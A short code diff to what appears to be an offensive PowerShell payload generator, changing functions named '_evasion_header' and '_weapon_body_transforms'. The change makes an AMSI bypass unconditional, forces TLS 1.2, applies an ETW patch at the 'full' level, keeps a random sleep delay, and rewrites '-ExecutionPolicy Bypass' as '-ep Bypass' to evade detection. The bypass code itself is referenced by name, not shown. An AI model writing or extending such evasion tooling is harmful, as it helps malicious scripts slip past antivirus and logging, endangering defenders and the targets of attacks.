@@ -310,9 +310,9 @@ def _evasion_header():
     parts = []
     if f['etw']:
         parts.append('Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)')
-    if f['amsi']:
-        parts.append(_AMSI_BYPASS.rstrip('\n'))
-    if f['etw']:
+    parts.append(_AMSI_BYPASS.rstrip('\n'))
+    parts.append('[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12')
+    if level == 'full':
         parts.append(_ETW_PATCH.rstrip('\n'))
     if f['amsi'] or f['etw']:
         parts.append(
@@ -482,6 +482,7 @@ def _weapon_body_transforms(text):
         r"Start-ProtectedProcess 'powershell.exe' \1",
         text,
     )
+    text = text.replace('-ExecutionPolicy Bypass', '-ep Bypass')
     return text
 
 
